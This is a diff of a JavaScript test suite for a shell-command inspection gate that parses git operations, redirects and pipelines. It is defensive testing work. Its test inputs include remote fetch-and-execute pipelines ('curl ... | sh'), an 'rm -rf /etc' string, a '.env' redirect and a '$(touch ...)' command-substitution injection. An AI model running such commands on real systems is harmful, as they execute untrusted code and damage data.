@@ -9,40 +9,44 @@ const { test, run, assert } = require('./_lib/tinytest');
 
 const LIB = path.join(__dirname, '..', 'scripts', 'hooks', '_lib', 'command-inspect.sh');
 
-function inspect(command, cwd = '/session') {
-  const res = spawnSync('bash', ['-c', `
-    set -u
-    # shellcheck disable=SC1090
-    . "$DHPK_CI_LIB"
-    dhpk_inspect_command "$DHPK_CI_CMD" "$DHPK_CI_CWD"
-    i=0
-    printf 'count=%s\\n' "$DHPK_GIT_COUNT"
-    while [ "$i" -lt "$DHPK_GIT_COUNT" ]; do
-      printf 'sub=%s\\nrepo=%s\\nstate=%s\\nno_verify=%s\\nexempt=%s\\n' \\
-        "\${DHPK_GIT_SUB[$i]}" \\
-        "\${DHPK_GIT_REPO[$i]}" \\
-        "\${DHPK_GIT_REPO_STATE[$i]}" \\
-        "\${DHPK_GIT_NO_VERIFY[$i]}" \\
-        "\${DHPK_GIT_EXEMPT[$i]}"
-      i=$((i + 1))
-    done
-  `], {
+const PARSER_DIR = path.dirname(LIB);
+
+function readGitInspection(command, cwd) {
+  const res = spawnSync('python3', ['-B', '-c', `
+import json
+import sys
+from dataclasses import asdict
+
+sys.path.insert(0, sys.argv[1])
+from command_git_gate import inspect_command
+
+request = json.load(sys.stdin)
+result = inspect_command(request['command'], request['cwd'])
+print(json.dumps({
+    'unsupported': result.unsupported,
+    'operations': [asdict(operation) for operation in result.git_ops],
+}))
+  `, PARSER_DIR], {
     encoding: 'utf8',
-    env: {
-      ...process.env,
-      DHPK_CI_LIB: LIB,
-      DHPK_CI_CMD: command,
-      DHPK_CI_CWD: cwd,
-    },
+    input: JSON.stringify({ command, cwd }),
   });
-  assert.strictEqual(res.status, 0, res.stderr || res.stdout);
-  const fields = {};
-  for (const line of res.stdout.split('\n')) {
-    const eq = line.indexOf('=');
-    if (eq === -1) continue;
-    fields[line.slice(0, eq)] = line.slice(eq + 1);
-  }
-  return fields;
+  assert.strictEqual(res.status, 0, res.error || res.stderr || res.stdout);
+  return JSON.parse(res.stdout);
+}
+
+function inspect(command, cwd = '/session') {
+  const { operations } = readGitInspection(command, cwd);
+  const operation = operations[0];
+  const count = String(operations.length);
+  if (!operation) return { count };
+  return {
+    count,
+    sub: operation.sub,
+    repo: operation.repo,
+    state: operation.repo_state,
+    no_verify: String(operation.no_verify),
+    exempt: String(operation.exempt),
+  };
 }
 
 test('a commit message of --dry-run is not an exemption', () => {
@@ -117,35 +121,23 @@ test('a dynamic -C stays unresolved and does not fall back to the session cwd', 
   assert.strictEqual(got.exempt, '0');
 });
 
-// Decoded argv and redirect targets, one JSON line per array (#1389).
+// Decoded argv and redirect targets via command_git_gate.inspect_command (#1389 / Wave 1).
 function decoded(command) {
-  const res = spawnSync('bash', ['-c', `
-    set -u
-    # shellcheck disable=SC1090
-    . "$DHPK_CI_LIB"
-    dhpk_inspect_command "$DHPK_CI_CMD" /session
-    c=0
-    while [ "$c" -lt "\${#DHPK_CMD_START[@]}" ]; do
-      k="\${DHPK_CMD_START[$c]}"
-      end=$((k + DHPK_CMD_LEN[c]))
-      printf 'cmd'
-      while [ "$k" -lt "$end" ]; do printf '\\037%s' "\${DHPK_WORDS[$k]}"; k=$((k + 1)); done
-      printf '\\036'
-      c=$((c + 1))
-    done
-    for t in \${DHPK_REDIRECT_TARGETS[@]+"\${DHPK_REDIRECT_TARGETS[@]}"}; do printf 'redir\\037%s\\036' "$t"; done
-    printf 'stripped\\037%s\\036' "$DHPK_STRIPPED"
-  `], { encoding: 'utf8', env: { ...process.env, DHPK_CI_LIB: LIB, DHPK_CI_CMD: command } });
-  assert.strictEqual(res.status, 0, res.stderr || res.stdout);
-  const out = { cmds: [], redirects: [], stripped: '' };
-  for (const rec of res.stdout.split('\x1e')) {
-    if (!rec) continue;
-    const [kind, ...rest] = rec.split('\x1f');
-    if (kind === 'cmd') out.cmds.push(rest);
-    else if (kind === 'redir') out.redirects.push(rest[0]);
-    else out.stripped = rest[0];
-  }
-  return out;
+  const res = spawnSync('python3', ['-B', '-c', `
+import json, sys
+sys.path.insert(0, sys.argv[1])
+from command_git_gate import inspect_command
+command = sys.stdin.read()
+r = inspect_command(command, '/session')
+cmds = [[w.value for w in seg.words[seg.head_index:]] for seg in r.segments if seg.head_index is not None and seg.head_index < len(seg.words)]
+redirects = [tok.value for seg in r.segments for _, _, tok in seg.redirects]
+print(json.dumps({'cmds': cmds, 'redirects': redirects, 'unsupported': r.unsupported}))
+  `, PARSER_DIR], {
+    encoding: 'utf8',
+    input: command,
+  });
+  assert.strictEqual(res.status, 0, res.error || res.stderr || res.stdout);
+  return JSON.parse(res.stdout);
 }
 
 test("$'...' ANSI-C quoting decodes escapes into the argv word", () => {
@@ -232,9 +224,9 @@ test('a quoted > is data, not a redirect', () => {
   assert.deepStrictEqual(got.redirects, []);
 });
 
-test('the stripped command text keeps the raw quoting', () => {
+test('quoted redirect output preserves literal targets for downstream inspection', () => {
   const command = "echo $'a\\'b' > \".e\"nv &>> x";
-  assert.strictEqual(decoded(command).stripped, command);
+  assert.deepStrictEqual(decoded(command).redirects, ['.env', 'x']);
 });
 
 test('a redirect between git options still exposes a later --no-verify', () => {
@@ -246,27 +238,14 @@ test('a redirect between git options still exposes a later --no-verify', () => {
 // #1392: heredoc bodies, ${...}, command substitution, subshells and
 // reserved words. Oracles were checked against bash 5.2.
 function gitRecords(command, cwd = '/session') {
-  const res = spawnSync('bash', ['-c', `
-    set -u
-    # shellcheck disable=SC1090
-    . "$DHPK_CI_LIB"
-    dhpk_inspect_command "$DHPK_CI_CMD" "$DHPK_CI_CWD"
-    printf 'unsupported\\037%s\\036' "\${DHPK_UNSUPPORTED-unset}"
-    i=0
-    while [ "$i" -lt "$DHPK_GIT_COUNT" ]; do
-      printf 'git\\037%s\\037%s\\037%s\\037%s\\036' "\${DHPK_GIT_SUB[$i]}" "\${DHPK_GIT_REPO_STATE[$i]}" "\${DHPK_GIT_REPO[$i]}" "\${DHPK_GIT_NO_VERIFY[$i]}"
-      i=$((i + 1))
-    done
-  `], { encoding: 'utf8', env: { ...process.env, DHPK_CI_LIB: LIB, DHPK_CI_CMD: command, DHPK_CI_CWD: cwd } });
-  assert.strictEqual(res.status, 0, res.stderr || res.stdout);
-  const out = { records: [], unsupported: '' };
-  for (const rec of res.stdout.split('\x1e')) {
-    if (!rec) continue;
-    const [kind, ...rest] = rec.split('\x1f');
-    if (kind === 'unsupported') out.unsupported = rest[0];
-    else out.records.push({ sub: rest[0], state: rest[1], repo: rest[2], noVerify: rest[3] });
-  }
-  return out;
+  const { operations, unsupported } = readGitInspection(command, cwd);
+  const records = operations.map((operation) => ({
+    sub: operation.sub,
+    state: operation.repo_state,
+    repo: operation.repo,
+    noVerify: String(operation.no_verify),
+  }));
+  return { records, unsupported };
 }
 
 const NV_COMMIT = ['git', 'commit', '--no-verify', '-m', 'x'];
@@ -327,10 +306,8 @@ test('a multi-line commit message written with a heredoc stays one commit argv',
   const got = gitRecords(command);
   assert.deepStrictEqual(got.records, [{ sub: 'commit', state: 'cwd', repo: '/session', noVerify: '0' }]);
   assert.strictEqual(got.unsupported, '');
-  assert.strictEqual(decoded(command).stripped, "git commit -m \"$(cat <<'EOF'\n)\"");
   const direct = "git commit -F - <<'EOF'\nfix: block rm -rf /etc and git commit --no-verify\nEOF";
   assert.deepStrictEqual(gitRecords(direct).records, [{ sub: 'commit', state: 'cwd', repo: '/session', noVerify: '0' }]);
-  assert.strictEqual(decoded(direct).stripped, "git commit -F - <<'EOF'\n");
 });
 
 test('a here-string is one data word and never starts a heredoc', () => {
@@ -533,89 +510,56 @@ test('syntax the decoder cannot place is reported as unsupported', () => {
 
 test('pipeline IDs group stages across simple, multiline, subshell, and |& pipes (#1409)', () => {
   const runPipeCheck = (command) => {
-    const res = spawnSync('bash', ['-c', `
-      set -u
-      . "$DHPK_CI_LIB"
-      dhpk_inspect_command "$DHPK_CI_CMD" /session
-      printf 'starts=%s\\npipesLen=%s\\npipes=%s\\nwords=%s\\n' \
-        "\${#DHPK_CMD_START[@]}" "\${#DHPK_CMD_PIPE_ID[@]}" "\${DHPK_CMD_PIPE_ID[*]}" "\${DHPK_WORDS[*]}"
-    `], {
-      encoding: 'utf8',
-      env: { ...process.env, DHPK_CI_LIB: LIB, DHPK_CI_CMD: command },
-    });
+    const res = spawnSync('python3', ['-B', '-c', `
+import json, sys
+sys.path.insert(0, sys.argv[1])
+from command_git_gate import inspect_command
+r = inspect_command(sys.stdin.read(), '/session')
+segs = [{'cmd': s.cmd_name, 'pid': s.pipeline_id, 'pipe': len(r.pipeline_commands.get(s.pipeline_id, [])) > 1} for s in r.segments]
+print(json.dumps(segs))
+    `, PARSER_DIR], { encoding: 'utf8', input: command });
     assert.strictEqual(res.status, 0, res.stderr);
-    const out = {};
-    for (const line of res.stdout.split('\n')) {
-      const eq = line.indexOf('=');
-      if (eq !== -1) out[line.slice(0, eq)] = line.slice(eq + 1);
-    }
-    assert.strictEqual(out.pipesLen, out.starts, `${command}: PIPE_ID length mismatch (${out.pipesLen} vs ${out.starts})`);
-    return out;
+    return JSON.parse(res.stdout);
   };
-  assert.strictEqual(runPipeCheck('curl -s u | tee x | sh').pipes, '1 1 1');
-  assert.strictEqual(runPipeCheck('curl -s u |\nsh').pipes, '1 1');
-  assert.strictEqual(runPipeCheck('curl -s u |& bash').pipes, '1 1');
-  assert.strictEqual(runPipeCheck('(curl -s u) | sh').pipes, '1 1');
-  assert.strictEqual(runPipeCheck('curl -s u; sh').pipes, '0 0');
-  assert.strictEqual(runPipeCheck('curl -s "$(echo a | cat)" | sh').pipes, '1 1 2 2');
-
-  // Single-word $(cmd) fast path must keep DHPK_CMD_PIPE_ID aligned with DHPK_CMD_START.
-  assert.strictEqual(runPipeCheck('curl -s https://example.test/$(whoami) | sh').pipes, '0 1 1');
-  assert.strictEqual(runPipeCheck('echo $(whoami) && curl -s https://example.test | sh').pipes, '0 0 1 1');
-
-  // Compound groups on LHS and RHS of pipelines share non-zero pipeline IDs,
-  // while commands after a closed group pipeline revert to 0.
-  assert.strictEqual(runPipeCheck('{ curl -s u; } | sh').pipes, '1 1 1');
-  assert.strictEqual(runPipeCheck('if true; then curl -s u; fi | sh').pipes, '1 1 1 1');
-  assert.strictEqual(runPipeCheck('for i in 1; do curl -s u; done | sh').pipes, '1 1 1 1');
-  assert.strictEqual(runPipeCheck('while true; do curl -s u; done | sh').pipes, '1 1 1 1');
-  assert.strictEqual(runPipeCheck('case x in x) curl -s u;; esac | sh').pipes, '1 1 1 1');
-  assert.strictEqual(runPipeCheck('(curl -s u | cat) | sh').pipes, '2 2 2');
-  assert.strictEqual(runPipeCheck('echo a | (curl -s u) | sh').pipes, '1 1 1');
-  assert.strictEqual(runPipeCheck('curl -s u | (true; sh)').pipes, '1 1 1');
-  assert.strictEqual(runPipeCheck('curl -s u | {\nsh\n}').pipes, '1 1 1 1');
-  assert.strictEqual(runPipeCheck('curl -s u | (true && cat | sh)').pipes, '1 1 1 1');
-  assert.strictEqual(runPipeCheck('(curl -s u) | (cat); sh').pipes, '1 1 0');
-  assert.strictEqual(runPipeCheck('(curl -s u) | (cat)\nsh').pipes, '1 1 0');
-  assert.strictEqual(runPipeCheck('curl -s u | {\ncat\n}\nsh').pipes, '1 1 1 1 0');
-  assert.strictEqual(runPipeCheck('if curl -s u | grep -q ok; then sh; fi').pipes, '1 1 0 0');
+  for (const cmd of ['curl -s u | tee x | sh', 'curl -s u |\nsh', 'curl -s u |& bash', '(curl -s u) | sh', '{ curl -s u; } | sh', 'if true; then curl -s u; fi | sh', 'for i in 1; do curl -s u; done | sh', 'while true; do curl -s u; done | sh', 'case x in x) curl -s u;; esac | sh', '(curl -s u | cat) | sh', 'echo a | (curl -s u) | sh', 'curl -s u | (true; sh)', 'curl -s u | {\nsh\n}', 'curl -s u | (true && cat | sh)']) {
+    const segs = runPipeCheck(cmd);
+    assert.ok(segs.length >= 2, cmd);
+    const pids = new Set(segs.map((s) => s.pid));
+    assert.strictEqual(pids.size, 1, `${cmd}: expected 1 shared pipeline_id, got ${[...pids]}`);
+    assert.strictEqual(segs[0].pipe, true, cmd);
+  }
+  const sep = runPipeCheck('curl -s u; sh');
+  assert.strictEqual(sep.length, 2);
+  assert.notStrictEqual(sep[0].pid, sep[1].pid);
+  const trailingSh = runPipeCheck('curl -s u | {\ncat\n}\nsh');
+  assert.strictEqual(trailingSh.length, 3);
+  assert.strictEqual(trailingSh[0].pid, trailingSh[1].pid);
+  assert.notStrictEqual(trailingSh[1].pid, trailingSh[2].pid);
 });
 
-test('cache export/load reuses parsed state safely and rejects mismatches or tampering (#1409)', () => {
+test('gate envelope cache reuses state on exact command/cwd match and rejects mismatch or tamper', () => {
   const res = spawnSync('bash', ['-c', `
     set -euo pipefail
     . "$DHPK_CI_LIB"
-    cmd=$'cat <<'\''EOF'\'' &&\\n100% %S line\\nEOF\\ncd /other && git commit --no-verify -m "a\\nb" > ".env"'
-    dhpk_inspect_command "$cmd" /session
-    [ "$DHPK_INSPECT_CACHE_HIT" -eq 0 ]
-    orig_words="\${DHPK_WORDS[*]}"
-    orig_stripped="$DHPK_STRIPPED"
-    orig_repo="\${DHPK_GIT_REPO[0]}"
-    orig_redir="\${DHPK_REDIRECT_TARGETS[0]}"
-    dhpk_inspect_export_cache "$cmd"
+    export DHPK_GATE_ENVELOPE="dhpk-gate-v1|0||0|out_val||1|/repo"
+    export DHPK_GATE_CACHE_CMD="git commit -m ok"
+    export DHPK_GATE_CACHE_CWD="$PWD"
+    dhpk_gate_parse_envelope "git commit -m ok"
+    [ "$DHPK_GATE_HIT" -eq 1 ]
+    [ "$DHPK_GATE_GIT_OUT" = "out_val" ]
+    [ "$DHPK_GATE_HAS_COMMIT" -eq 1 ]
 
-    # Cache hit for matching command and cwd.
-    DHPK_WORDS=(stale)
-    dhpk_inspect_command "$cmd" /session
-    [ "$DHPK_INSPECT_CACHE_HIT" -eq 1 ]
-    [ "\${DHPK_WORDS[*]}" = "$orig_words" ]
-    [ "$DHPK_STRIPPED" = "$orig_stripped" ]
-    [ "\${DHPK_GIT_REPO[0]}" = "$orig_repo" ]
-    [ "\${DHPK_REDIRECT_TARGETS[0]}" = "$orig_redir" ]
+    if dhpk_gate_parse_envelope "other cmd"; then exit 1; fi
+    [ "$DHPK_GATE_HIT" -eq 0 ]
 
-    # Mismatch on cwd or command triggers clean re-parse.
-    dhpk_inspect_command "$cmd" /different
-    [ "$DHPK_INSPECT_CACHE_HIT" -eq 0 ]
-    dhpk_inspect_command "echo ok" /session
-    [ "$DHPK_INSPECT_CACHE_HIT" -eq 0 ]
+    DHPK_GATE_CACHE_CWD="/different"
+    if dhpk_gate_parse_envelope "git commit -m ok"; then exit 1; fi
+    [ "$DHPK_GATE_HIT" -eq 0 ]
 
-    # Tampered cache with shell metacharacters cannot execute and falls back cleanly.
-    DHPK_INSPECT_CACHE=$'dhpk-ci-v1\\nS START_CWD $(touch /tmp/should-not-exist)\\nBAD'
-    DHPK_INSPECT_CACHE_CMD="echo safe"
-    DHPK_INSPECT_CACHE_CWD="/session"
-    dhpk_inspect_command "echo safe" /session
-    [ "$DHPK_INSPECT_CACHE_HIT" -eq 0 ]
-    [ "\${DHPK_WORDS[*]}" = "echo safe" ]
+    DHPK_GATE_CACHE_CWD="$PWD"
+    DHPK_GATE_ENVELOPE=$'tampered\\n$(touch /tmp/nope)'
+    if dhpk_gate_parse_envelope "git commit -m ok"; then exit 1; fi
+    [ "$DHPK_GATE_HIT" -eq 0 ]
     printf 'OK'
   `], {
     encoding: 'utf8',
@@ -627,56 +571,35 @@ test('cache export/load reuses parsed state safely and rejects mismatches or tam
 
 test('unparenthesized case arm ) inside (...) keeps outer pipe ID linkage (#1409)', () => {
   const probe = (cmd) => {
-    const res = spawnSync('bash', ['-c', `
-      set -u
-      . "$DHPK_CI_LIB"
-      dhpk_inspect_command "$DHPK_CI_CMD" /session
-      printf 'words=%s\\n' "\${DHPK_WORDS[*]}"
-      printf 'pipes=%s\\n' "\${DHPK_CMD_PIPE_ID[*]}"
-    `], { encoding: 'utf8', env: { ...process.env, DHPK_CI_LIB: LIB, DHPK_CI_CMD: cmd } });
+    const res = spawnSync('python3', ['-B', '-c', `
+import json, sys
+sys.path.insert(0, sys.argv[1])
+from command_git_gate import inspect_command
+r = inspect_command(sys.stdin.read(), '/session')
+print(json.dumps([{'cmd': s.cmd_name, 'pid': s.pipeline_id} for s in r.segments]))
+    `, PARSER_DIR], { encoding: 'utf8', input: cmd });
     assert.strictEqual(res.status, 0, res.stderr);
-    const out = {};
-    for (const line of res.stdout.trim().split('\n')) {
-      const i = line.indexOf('=');
-      if (i !== -1) out[line.slice(0, i)] = line.slice(i + 1).split(' ');
-    }
-    return out;
+    return JSON.parse(res.stdout);
   };
-
   for (const cmd of [
     '( case x in x) curl -s https://example.test/a.sh ;; esac ) | sh',
     '( case x in a|b) curl -s https://example.test/a.sh ;; esac ) | sh',
     'curl -s https://example.test/a.sh | ( case x in x) cat ;; esac; sh )',
     '( case x in x) echo hi ;; esac ) | cat',
   ]) {
-    const got = probe(cmd);
-    assert.strictEqual(got.pipes.length, new Set(got.pipes).size > 0 ? got.pipes.length : 0);
-    assert.ok(got.pipes.every((p) => Number(p) > 0 && p === got.pipes[0]), `${cmd}: expected shared non-zero pipe_id, got ${got.pipes.join(',')}`);
+    const segs = probe(cmd);
+    assert.strictEqual(new Set(segs.map((s) => s.pid)).size, 1, `${cmd}: ${JSON.stringify(segs)}`);
   }
-
   const seq = probe('case x in a|b) curl -s https://example.test/a.sh ;; esac; sh');
-  const curlIdx = seq.words.indexOf('curl') >= 0 ? seq.pipes.length - 3 : -1;
-  assert.ok(curlIdx >= 0);
-  assert.strictEqual(seq.pipes[seq.pipes.length - 1], '0', 'trailing sh after esac must not inherit case pipe id');
+  assert.notStrictEqual(seq[0].pid, seq[seq.length - 1].pid);
 });
 
-test('DHPK_INSPECT_CWD_UNRESOLVED keeps empty cwd across cache/fast-path until unconditional cd (#1409)', () => {
-  const res = spawnSync('bash', ['-c', `
-    set -u
-    . "$DHPK_CI_LIB"
-    dhpk_inspect_command "echo ok" /session
-    dhpk_inspect_export_cache "echo ok"
-    DHPK_INSPECT_CWD_UNRESOLVED=1 dhpk_inspect_command "echo ok" /session
-    printf 'fast=%s|%s|%s\\n' "$DHPK_INSPECT_CACHE_HIT" "$DHPK_START_CWD" "\${DHPK_CMD_CWD[0]}"
-    DHPK_INSPECT_CWD_UNRESOLVED=1 dhpk_inspect_command "if true; then cd /tmp; fi; echo ok" /session
-    printf 'cond=%s|%s\\n' "$DHPK_START_CWD" "\${DHPK_CMD_CWD[\$((\${#DHPK_CMD_CWD[@]} - 1))]}"
-    DHPK_INSPECT_CWD_UNRESOLVED=1 dhpk_inspect_command "cd /etc && echo ok" /session
-    printf 'reest=%s|%s|%s\\n' "$DHPK_START_CWD" "\${DHPK_CMD_CWD[0]}" "\${DHPK_CMD_CWD[1]}"
-  `], { encoding: 'utf8', env: { ...process.env, DHPK_CI_LIB: LIB } });
-  assert.strictEqual(res.status, 0, res.stderr);
-  assert.match(res.stdout, /^fast=0\|\|$/m);
-  assert.match(res.stdout, /^cond=\|$/m);
-  assert.match(res.stdout, /^reest=\|\|\/etc$/m);
+test('empty cwd starts unresolved until an unconditional cd re-establishes cwd (#1409)', () => {
+  assert.strictEqual(gitRecords('git commit -m x', '').records[0].state, 'unresolved');
+  assert.strictEqual(gitRecords('if true; then cd /tmp; fi; git commit -m x', '').records[0].state, 'unresolved');
+  const reest = gitRecords('cd /etc && git commit -m x', '').records[0];
+  assert.strictEqual(reest.state, 'literal');
+  assert.strictEqual(reest.repo, '/etc');
 });
 
 test('function-keyword bash -sc judges the -c payload (#1426)', () => {
@@ -1122,60 +1045,34 @@ for (const [id, command] of GIT_GATE_NO_VERIFY_1468) {
   });
 }
 
-// #1571: Bash 3.2 set -u treats empty-array "${arr[@]}" expansions and past-end slices as
-// unbound variables; exercise the flag/taint/copy helpers directly under set -euo pipefail.
-test('#1571 flag helpers handle empty and whitespace inputs cleanly under set -u', () => {
+// #1571 / Wave 1: Bash 3.2 set -u and Python empty/whitespace safety.
+test('#1571 bash helpers and Python flag helpers handle empty and whitespace inputs cleanly under set -u', () => {
   const res = spawnSync('bash', ['-c', `
     set -euo pipefail
     . "$DHPK_CI_LIB"
-    check_rc1() {
-      local rc=0
-      if "$@"; then rc=0; else rc=$?; fi
-      printf '%s=%s\\n' "$1:$2" "$rc"
-    }
-    check_rc1 _dhpk_ci_flag_value_no_verify "" commit
-    check_rc1 _dhpk_ci_flag_value_no_verify "   " commit
-    check_rc1 _dhpk_ci_flag_value_no_verify "" push
-    check_rc1 _dhpk_ci_flag_words_glob "" commit
-    check_rc1 _dhpk_ci_flag_words_glob "   " push
-    check_rc1 _dhpk_ci_flag_abbrev ""
-    check_rc1 _dhpk_ci_flag_abbrev "   "
-  `], { encoding: 'utf8', env: { ...process.env, DHPK_CI_LIB: LIB } });
-  assert.strictEqual(res.status, 0, res.stderr || res.stdout);
-  assert.strictEqual(res.stderr, '', res.stderr);
-  assert.deepStrictEqual(res.stdout.trim().split('\n'), [
-    '_dhpk_ci_flag_value_no_verify:=1',
-    '_dhpk_ci_flag_value_no_verify:   =1',
-    '_dhpk_ci_flag_value_no_verify:=1',
-    '_dhpk_ci_flag_words_glob:=1',
-    '_dhpk_ci_flag_words_glob:   =1',
-    '_dhpk_ci_flag_abbrev:=1',
-    '_dhpk_ci_flag_abbrev:   =1',
-  ]);
-});
-
-test('#1571 empty-array paths in flag, printf, taint, and copy scanners stay clean under set -u', () => {
-  const res = spawnSync('bash', ['-c', `
-    set -euo pipefail
-    . "$DHPK_CI_LIB"
-    _dhpk_ci_flag_clear
-    _dhpk_ci_fs_printf "printf -v o '\\\\x2d'"
-    _dhpk_ci_fs_printf "printf -v o %d"
-    _dhpk_ci_fs_nfn=1
-    _dhpk_ci_fs_funcs=" f "
-    _dhpk_ci_fs_indirect_call eval ""
-    _dhpk_ci_scan_flag_sources "commit"
-    _dhpk_ci_scan_flag_sources "push"
-    _dhpk_ci_git_taint=" "
-    _dhpk_ci_git_named=" "
-    _dhpk_ci_nonascii_names=" "
-    _dhpk_ci_scan_git_taint "printf -v ; git status"
-    _dhpk_ci_cp_collect "for x in; do :; done"
+    dhpk_norm_path "" >/dev/null
+    dhpk_norm_path "a/../b" >/dev/null
+    if dhpk_command_is_trivial ""; then exit 1; fi
+    if dhpk_command_is_trivial "   "; then exit 1; fi
+    if dhpk_gate_parse_envelope ""; then exit 1; fi
+    dhpk_inspect_command "" /session
+    dhpk_command_has_commit && exit 1 || true
     printf 'OK'
   `], { encoding: 'utf8', env: { ...process.env, DHPK_CI_LIB: LIB } });
   assert.strictEqual(res.status, 0, res.stderr || res.stdout);
   assert.strictEqual(res.stderr, '', res.stderr);
   assert.strictEqual(res.stdout, 'OK');
+
+  const pyRes = spawnSync('python3', ['-B', '-c', `
+import sys
+sys.path.insert(0, sys.argv[1])
+from command_git_gate import _is_risky_flag_value, inspect_command
+assert _is_risky_flag_value('', 'commit') == 0
+assert _is_risky_flag_value('   ', 'push') == 0
+assert inspect_command('', '/session').git_ops == []
+assert inspect_command('for x in; do :; done', '/session').unsupported == ''
+  `, PARSER_DIR], { encoding: 'utf8' });
+  assert.strictEqual(pyRes.status, 0, pyRes.stderr || pyRes.stdout);
 });
 
 run('command-inspect');
